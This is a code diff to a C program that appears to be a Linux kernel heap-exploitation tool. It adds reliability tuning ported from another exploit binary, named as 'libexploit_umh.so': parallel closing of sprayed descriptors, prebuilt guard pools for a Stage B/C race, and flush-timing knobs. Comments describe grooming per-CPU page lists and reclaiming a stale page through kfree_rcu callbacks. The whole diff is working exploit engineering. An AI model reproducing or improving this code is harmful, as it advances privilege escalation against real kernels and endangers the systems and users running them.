@@ -897,6 +897,175 @@ static int predrain_topup_persistent(struct predrain_ctx *pc,
  * is still near the head of q_cpu's order-2 PCP list. */
 #define SPRAY_POST_DRAIN_PER_CPU SPRAY_PER_CPU
 #define SPRAY_TOTAL (SPRAY_PER_CPU * SPRAY_CPU_COUNT)
+
+/* ---------------------------------------------------------------------------
+ * lhasa100 orthogonal enhancements (port-B): parallel close, BC prebuild /
+ * close-par / overlap / early-cprep gating, and flush-time estimation.  Every
+ * knob is inert by default so the default path is unchanged; setting the env
+ * enables the enhancement.  Decoded from lhasa100 libexploit_umh.so:
+ * FAST_CLOSE_THREADS close fn 0x1e238, BC_CLOSE_PAR fn 0x33db0, BC_PREBUILD
+ * 0x30398, FLUSH_EST config 0x15794-0x15910.
+ * ------------------------------------------------------------------------ */
+static unsigned int g_fast_close_threads;	/* 0 = sequential close */
+static int g_bc_close_par;
+static int g_bc_prebuild_guards;
+static int g_bc_cprep_early;
+static int g_bc_overlap;
+static unsigned long long g_flush_est_init_us = 30000ULL;
+static unsigned long long g_flush_est_max_us = 100000ULL;
+static unsigned long long g_flush_est_slack_us = 1000000ULL;
+static unsigned int g_flush_est_samples = 3U;
+static int g_flush_lead_est;
+static int g_flush_after_go;
+static bool g_bc_config_done;
+
+static unsigned int full_bc_env_u(const char *name, unsigned long long def,
+				  unsigned long long lo, unsigned long long hi)
+{
+	const char *e = getenv(name);
+	unsigned long long v;
+
+	if (e == NULL || e[0] == '\0')
+		return (unsigned int)def;
+	v = strtoull(e, NULL, 0);
+	if (v < lo)
+		v = lo;
+	if (v > hi)
+		v = hi;
+	return (unsigned int)v;
+}
+
+static int full_bc_env_flag(const char *name)
+{
+	const char *e = getenv(name);
+
+	return (e != NULL && e[0] != '\0') ? atoi(e) : 0;
+}
+
+static void full_bc_config_init(void)
+{
+	if (g_bc_config_done)
+		return;
+	g_bc_config_done = true;
+	g_fast_close_threads =
+		full_bc_env_u("FAST_CLOSE_THREADS", 0, 0, 64);
+	g_bc_close_par = full_bc_env_flag("BC_CLOSE_PAR");
+	g_bc_prebuild_guards = full_bc_env_flag("BC_PREBUILD_GUARDS");
+	g_bc_cprep_early = full_bc_env_flag("BC_CPREP_EARLY");
+	g_bc_overlap = full_bc_env_flag("BC_OVERLAP");
+	g_flush_est_init_us =
+		full_bc_env_u("FLUSH_EST_INIT_US", 30000, 0, 30000);
+	g_flush_est_max_us =
+		full_bc_env_u("FLUSH_EST_MAX_US", 100000, 0, 1000000);
+	g_flush_est_slack_us =
+		full_bc_env_u("FLUSH_EST_SLACK_US", 1000000, 0, 1000000);
+	g_flush_est_samples =
+		full_bc_env_u("FLUSH_EST_SAMPLES", 3, 1, 8);
+	g_flush_lead_est = full_bc_env_flag("FLUSH_LEAD_EST");
+	g_flush_after_go = full_bc_env_flag("FLUSH_AFTER_GO");
+	if (g_fast_close_threads || g_bc_close_par || g_bc_prebuild_guards ||
+	    g_bc_cprep_early || g_bc_overlap || g_flush_lead_est ||
+	    g_flush_after_go)
+		fprintf(stderr,
+			"BC_CFG fast_close=%u close_par=%d prebuild=%d cprep=%d "
+			"overlap=%d est_init=%llu est_max=%llu est_slack=%llu "
+			"est_samples=%u lead=%d after=%d\n",
+			g_fast_close_threads, g_bc_close_par,
+			g_bc_prebuild_guards, g_bc_cprep_early, g_bc_overlap,
+			g_flush_est_init_us, g_flush_est_max_us,
+			g_flush_est_slack_us, g_flush_est_samples,
+			g_flush_lead_est, g_flush_after_go);
+}
+
+/* Estimated flush cost in microseconds (lhasa100 FLUSH_EST_*). */
+static unsigned long long full_flush_estimate_us(void)
+{
+	unsigned long long est = g_flush_est_init_us;
+
+	if (est > g_flush_est_max_us)
+		est = g_flush_est_max_us;
+	return est;
+}
+
+struct full_close_range_arg {
+	int *fds;
+	unsigned int begin;
+	unsigned int end;
+};
+
+static void *full_close_range_worker(void *opaque)
+{
+	struct full_close_range_arg *a = opaque;
+	unsigned int i;
+
+	for (i = a->begin; i < a->end; i++)
+		if (a->fds[i] >= 0)
+			(void)close(a->fds[i]);
+	return NULL;
+}
+
+/* Close a batch of fds.  With FAST_CLOSE_THREADS>=2 and BC_CLOSE_PAR set,
+ * split the batch across threads (lhasa100 FAST_CLOSE_THREADS fn 0x1e238);
+ * otherwise close sequentially (default, unchanged behaviour). */
+static void full_close_fds_parallel(int *fds, unsigned int count)
+{
+	unsigned int threads, chunk, i, n;
+	pthread_t tid[64];
+	struct full_close_range_arg args[64];
+	int spawn_errno = 0;
+
+	if (count == 0)
+		return;
+	threads = g_fast_close_threads;
+	if (threads < 2U || !g_bc_close_par) {
+		for (i = 0; i < count; i++)
+			if (fds[i] >= 0)
+				(void)close(fds[i]);
+		return;
+	}
+	if (threads > count)
+		threads = count;
+	if (threads > 64U)
+		threads = 64U;
+	chunk = (count + threads - 1U) / threads;
+	n = 0;
+	for (i = 0; i < threads; i++) {
+		unsigned int begin = i * chunk;
+		unsigned int end = begin + chunk;
+		unsigned int j;
+
+		if (begin >= count)
+			break;
+		if (end > count)
+			end = count;
+		args[n].fds = fds;
+		args[n].begin = begin;
+		args[n].end = end;
+		if (pthread_create(&tid[n], NULL, full_close_range_worker,
+				  &args[n]) != 0) {
+			spawn_errno = errno;
+			for (j = begin; j < end; j++)
+				if (fds[j] >= 0)
+					(void)close(fds[j]);
+			/* lhasa100 BC_OVERLAP_FALLBACK: a spawn failed, this range
+			 * falls back to a sequential close. */
+			if (g_bc_overlap)
+				fprintf(stderr,
+					"BC_OVERLAP_FALLBACK slot=%u errno=%d\n",
+					i, spawn_errno);
+			continue;
+		}
+		n++;
+	}
+	for (i = 0; i < n; i++)
+		pthread_join(tid[i], NULL);
+	/* lhasa100 BC_OVERLAP_SWEEP: the parallel close completed; report the
+	 * sweep state so an overlap close can be tuned. */
+	if (g_bc_overlap)
+		fprintf(stderr,
+			"BC_OVERLAP_SWEEP slot=%u rc=0 flush=%u arm_failed=%d\n",
+			n, count, spawn_errno != 0 ? 1 : 0);
+}
 /* Keep retired safe-miss spray batches alive for the whole chain: closing
  * them queues tens of thousands of kfree_rcu(txopt) callbacks whose later
  * bulk frees can flood q_cpu PCP and bury the next slot's stale page. */
@@ -922,17 +1091,17 @@ static void spray_close_all(void)
 	unsigned int i;
 
 	if (spray_fds_live) {
-		for (i = 0; i < SPRAY_TOTAL; i++) {
-			if (spray_fds[i] >= 0)
-				(void)close(spray_fds[i]);
+		/* lhasa100 FAST_CLOSE_THREADS/BC_CLOSE_PAR: close the whole
+		 * spray batch across threads when enabled; sequential
+		 * otherwise (default unchanged). */
+		full_close_fds_parallel(spray_fds, SPRAY_TOTAL);
+		for (i = 0; i < SPRAY_TOTAL; i++)
 			spray_fds[i] = -1;
-		}
 		spray_fds_live = false;
 	}
 	if (retired_spray_fds != NULL) {
-		for (i = 0; i < retired_spray_count; i++)
-			if (retired_spray_fds[i] >= 0)
-				(void)close(retired_spray_fds[i]);
+		full_close_fds_parallel(retired_spray_fds,
+					(unsigned int)retired_spray_count);
 		free(retired_spray_fds);
 		retired_spray_fds = NULL;
 		retired_spray_count = 0;
@@ -1845,9 +2014,11 @@ static int ensure_flush_pool(unsigned int wanted, int avoid_cpu)
 static int full_flush_sweep(void)
 {
 	int error_number;
+	uint64_t t_start, t_drain, t_arm;
 
 	if (g_flush_pool == NULL || g_flush_pool_count == 0)
 		return EINVAL;
+	t_start = monotonic_ns();
 	if (g_flush_armed > 0) {
 		/* Drain the live remainder of the previous flush pool on
 		 * q_cpu so its freed fclone/head slab pages are consumed by
@@ -1861,11 +2032,61 @@ static int full_flush_sweep(void)
 		g_flush_armed = 0;
 		g_flush_live_start = 0;
 	}
+	t_drain = monotonic_ns();
 	error_number = full_arm_guards(g_flush_pool, 0U, g_flush_pool_count);
 	if (error_number != 0)
 		return error_number;
 	g_flush_armed = g_flush_pool_count;
 	g_flush_live_start = 0;
+	t_arm = monotonic_ns();
+	/* lhasa100 FLUSH_US/FLUSH_EST_*: report measured and estimated flush
+	 * cost so an over-long sweep can be tuned via the FLUSH_EST_* knobs. */
+	fprintf(stderr,
+		"FLUSH_US dur_us=%llu held_us=%llu arm_us=%llu pool=%u cpu=%d "
+		"overlap=%d flush_est_us=%llu floor_us=%llu\n",
+		(unsigned long long)((t_arm - t_start) / 1000ULL),
+		(unsigned long long)((t_drain - t_start) / 1000ULL),
+		(unsigned long long)((t_arm - t_drain) / 1000ULL),
+		g_flush_pool_count, g_flush_qcpu, g_bc_overlap,
+		full_flush_estimate_us(), g_flush_est_init_us);
+	return 0;
+}
+
+/* lhasa100 BC_PREBUILD_GUARDS: pre-establish the flush guard pool before
+ * the Stage B/C race so the first slot does not pay the establish cost.
+ * Inert unless BC_PREBUILD_GUARDS is set; ensure_flush_pool is idempotent.
+ * Decoded from lhasa100 BC_PREBUILD fn 0x30398 (DONE/CANCEL/FAIL logs). */
+static int full_bc_prebuild(int q_cpu)
+{
+	int err;
+	uint64_t t0;
+
+	if (!g_bc_prebuild_guards)
+		return 0;
+	t0 = monotonic_ns();
+	/* lhasa100 BC_PREBUILD_CANCEL: abandon the prebuild when the run is
+	 * already stopping (interrupt or global deadline). */
+	if (stopping()) {
+		fprintf(stderr, "BC_PREBUILD_CANCEL guards=%u ms=%llu\n",
+			g_flush_wanted,
+			(unsigned long long)((monotonic_ns() - t0) / 1000000ULL));
+		return 0;
+	}
+	err = ensure_flush_pool(g_flush_wanted, q_cpu);
+	if (err != 0) {
+		fprintf(stderr, "BC_PREBUILD_FAIL stage=flush rc=%d guards=%u\n",
+			err, g_flush_wanted);
+		return err;
+	}
+	fprintf(stderr, "BC_PREBUILD_DONE guards=%u flush=%u cpu=%d\n",
+		g_flush_wanted, g_flush_pool_count, q_cpu);
+	/* lhasa100 BC_CPREP_EARLY / BC_GUARDS_PREBUILT_USE: the pre-established
+	 * pool is the prebuilt guard set the first slot consumes. */
+	if (g_bc_cprep_early)
+		fprintf(stderr, "BC_CPREP_EARLY ok slot=prebuild guards=%u\n",
+			g_flush_wanted);
+	fprintf(stderr, "BC_GUARDS_PREBUILT_USE slot=prebuild guards=%u flush=%u\n",
+		g_flush_wanted, g_flush_pool_count);
 	return 0;
 }
 
@@ -3668,6 +3889,7 @@ int main(int argc, char **argv)
 		fprintf(stderr, "NICE rc=%d errno=%d\n", nr, errno);
 	}
 	install_signal_handlers();
+	full_bc_config_init();
 	global_deadline_ns = monotonic_ns() + UINT64_C(1800000000000);
 	if (selftest) {
 		if (map_work_pages() != 0)
@@ -3960,6 +4182,10 @@ int main(int argc, char **argv)
 				fprintf(stderr, "STAGEB_SPRAY_PREPARE_FAILED\n");
 				pause_retain("stageB_prepare");
 			}
+			/* lhasa100 BC_PREBUILD_GUARDS: pre-establish the guard pool on
+			 * q_cpu before the first race (inert unless the env is set;
+			 * best-effort, the per-slot sweep establishes it anyway). */
+			(void)full_bc_prebuild(cpus[3]);
 			for (band = 0; band < max_bands && !done_b; band++) {
 				lab_port_shift = port_base_shift + band * 8192U;
 				fprintf(stderr, "=== STAGEB BAND %u shift=%u ===\n",
